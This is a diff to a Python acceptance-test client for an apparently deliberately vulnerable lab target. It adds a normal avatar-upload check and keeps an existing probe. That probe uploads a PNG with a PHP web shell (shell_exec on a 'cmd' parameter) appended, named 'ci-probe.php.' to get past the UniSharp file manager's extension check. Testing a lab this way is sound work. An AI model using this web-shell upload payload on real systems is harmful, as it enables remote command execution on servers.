@@ -2,6 +2,7 @@
 """Environment Lab acceptance client. Runs only against the disposable CI target."""
 import os
 import re
+import base64
 import subprocess
 import tempfile
 from pathlib import Path
@@ -69,12 +70,40 @@ def main():
     profile = session.get(f"{base}/management/profile", timeout=timeout)
     profile.raise_for_status()
     assert "Profile Picture" in profile.text, "profile page was not reached"
+    token = re.search(r'name="_token"\s+value="([^"]+)"', profile.text)
+    assert token, "authenticated profile page did not expose a fresh CSRF token"
+
+    # A normal image upload must become the authenticated user's persistent profile picture.
+    avatar_image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAIAAAACCAIAAAD91JpzAAAAFUlEQVR4nGP4HxAQsOU/AxD/vxMAADQCB9E6LL2hAAAAAElFTkSuQmCC")
+    avatar_upload = session.post(
+        f"{base}/upload", data={"_token": token.group(1)},
+        files={"upload": ("profile-avatar.png", avatar_image, "image/png")},
+        timeout=timeout
+    )
+    assert avatar_upload.status_code in (200, 201), f"profile image upload returned HTTP {avatar_upload.status_code}"
+    avatar_result = avatar_upload.json()
+    assert avatar_result.get("url"), "UniSharp upload did not return an image URL"
+    avatar_saved = session.post(
+        f"{base}/management/profile/avatar",
+        data={"_token": token.group(1), "url": avatar_result["url"]},
+        timeout=timeout
+    )
+    assert avatar_saved.status_code == 200 and avatar_saved.json().get("url"), "profile image was not saved"
+    rejected_avatar = session.post(
+        f"{base}/management/profile/avatar",
+        data={"_token": token.group(1), "url": "https://example.invalid/storage/files/avatar.png"},
+        timeout=timeout
+    )
+    assert rejected_avatar.status_code == 422, "external avatar URL was accepted"
+    profile = session.get(f"{base}/management/profile", timeout=timeout)
+    profile.raise_for_status()
+    assert avatar_saved.json()["url"] in profile.text and "avatar-image" in profile.text
+    print("PASS: ordinary UniSharp image upload persists and displays the member profile picture")
 
     # Exercise the real UniSharp upload route using an image/PHP polyglot fixture.
     token = re.search(r'name="_token"\s+value="([^"]+)"', profile.text)
     assert token, "profile page did not expose a CSRF token"
-    import base64
-    image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+/lWQAAAAASUVORK5CYII=")
+    image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAIAAAACCAIAAAD91JpzAAAAFUlEQVR4nGP4HxAQsOU/AxD/vxMAADQCB9E6LL2hAAAAAElFTkSuQmCC")
     polyglot = image + b"\n<?php echo shell_exec($_GET['cmd'] ?? 'id'); ?>"
     uploaded = session.post(f"{base}/upload", data={"_token": token.group(1)},
                             files={"upload": ("ci-probe.php.", polyglot, "image/png")},
